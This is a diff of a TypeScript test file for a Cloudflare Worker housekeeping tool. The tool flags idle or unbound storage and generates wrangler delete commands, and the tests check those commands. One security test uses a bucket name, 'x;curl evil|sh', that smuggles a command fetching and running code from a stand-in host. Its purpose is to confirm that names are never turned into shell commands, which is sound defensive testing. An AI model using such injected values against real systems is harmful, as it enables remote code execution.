@@ -9,7 +9,7 @@ import { fmtBytes } from '../src/shared/limits';
 import type { Finding } from '../src/shared/types';
 import type { WorkerMeta, WorkerStats } from '../src/worker/checks';
 import { upsertAccount } from '../src/worker/db';
-import { activityOf, boundByMap, storageStatus, zombieFindings, type InventoryFacts, type StorageFact } from '../src/worker/hygiene';
+import { activityOf, boundByMap, storageStatus, unjudgedStorage, zombieFindings, type InventoryFacts, type StorageFact } from '../src/worker/hygiene';
 import { housekeepingSummary } from '../src/worker/overview';
 import { buildResources } from '../src/worker/resources';
 import { runScan } from '../src/worker/scan';
@@ -127,6 +127,18 @@ describe('not bound to any Worker, with evidence', () => {
   });
 });
 
+describe('while the bindings of a Worker are not known', () => {
+  const s = (id: string, over: Partial<StorageFact> = {}): StorageFact => ({ kind: 'kv', id, name: id, boundBy: [], lastActiveHour: null, ...over });
+
+  it('only what may still hold is kept', () => {
+    const facts = inv([
+      s('free'), s('bound', { boundBy: ['api'], lastActiveHour: hoursAgo(1) }), s('idle', { boundBy: ['api'] }),
+      s('queue', { kind: 'queues', inUse: true }), s('busy', { lastActiveHour: hoursAgo(3) }), s('earlier', { lastActiveHour: hoursAgo(240) }),
+    ], { bindingsComplete: false });
+    expect(unjudgedStorage(NOW, facts, tf)).toEqual(['unbound-kv-free', 'bound-idle-kv-idle', 'unbound-kv-earlier']);
+  });
+});
+
 describe('bound but idle', () => {
   it('flags storage a busy Worker binds but never uses', () => {
     const fs = byCode(zombieFindings(NOW, [worker('api', [{ type: 'd1', name: 'DB', target: 'db-uuid' }])], [stats('api', 1)],
@@ -154,7 +166,8 @@ describe('bound but idle', () => {
 });
 
 describe('what deleting a zombie Worker leaves behind', () => {
-  const meta = [worker('old-api', [{ type: 'kv_namespace', name: 'C', target: KV }]), worker('web', [])];
+  const bucket = (target: string, jurisdiction?: string) => ({ type: 'r2_bucket', name: 'B', target, ...(jurisdiction ? { jurisdiction } : {}) });
+  const meta = [worker('old-api', [{ type: 'kv_namespace', name: 'C', target: KV }, bucket('shared', 'default'), bucket('files', 'default')]), worker('web', [])];
   const storage: StorageFact[] = [
     { kind: 'kv', id: KV, name: 'sessions', boundBy: ['old-api'], lastActiveHour: null },
     { kind: 'd1', id: 'db-uuid', name: 'old-db', boundBy: ['old-api'], lastActiveHour: null },
@@ -177,6 +190,19 @@ describe('what deleting a zombie Worker leaves behind', () => {
     expect(c.note).toContain('files still had operations');
     // Storage only this Worker binds is listed here, not raised a second time as bound but idle.
     expect(Object.keys(fs).filter((k) => k.startsWith('bound-idle'))).toEqual(['bound-idle-r2-shared']);
+  });
+
+  it('leaves out a bucket it may not be the one to use: an older binding fits every bucket of its name', () => {
+    const buckets: StorageFact[] = ['media', 'eu_media'].map((id) => ({ kind: 'r2', id, name: 'media', lastActiveHour: null }));
+    const left = (jurisdiction?: string) => {
+      const old = [worker('old', [bucket('media', jurisdiction)])];
+      const owners = boundByMap(old, buckets);
+      const facts = inv(buckets.map((b) => ({ ...b, boundBy: owners.get(`r2|${b.id}`) })));
+      return cleanupFor(byCode(zombieFindings(NOW, old, [stats('old', 0)], facts, tf))['no-traffic'])!.commands;
+    };
+    expect(left()).toEqual(['npx wrangler delete --name old']);
+    expect(left('default')).toEqual(['npx wrangler delete --name old', 'npx wrangler r2 bucket delete media']);
+    expect(left('eu')).toEqual(['npx wrangler delete --name old', 'npx wrangler r2 bucket delete media --jurisdiction eu']);
   });
 
   it('gives no command for names that are not shell-safe', () => {
@@ -244,7 +270,7 @@ describe('security and cost of the housekeeping changes', () => {
 
   it('never turns a resource name from the API into part of a command', () => {
     // A D1 name with a space must not become a command for a different database ("my").
-    const meta = [worker('old', [])];
+    const meta = [worker('old', [{ type: 'r2_bucket', name: 'B', target: 'b', jurisdiction: 'default' }])];
     const evil: StorageFact[] = [
       { kind: 'd1', id: 'u1', name: 'my db', boundBy: ['old'], lastActiveHour: null },
       { kind: 'r2', id: 'b', name: 'x;curl evil|sh', boundBy: ['old'], lastActiveHour: null },
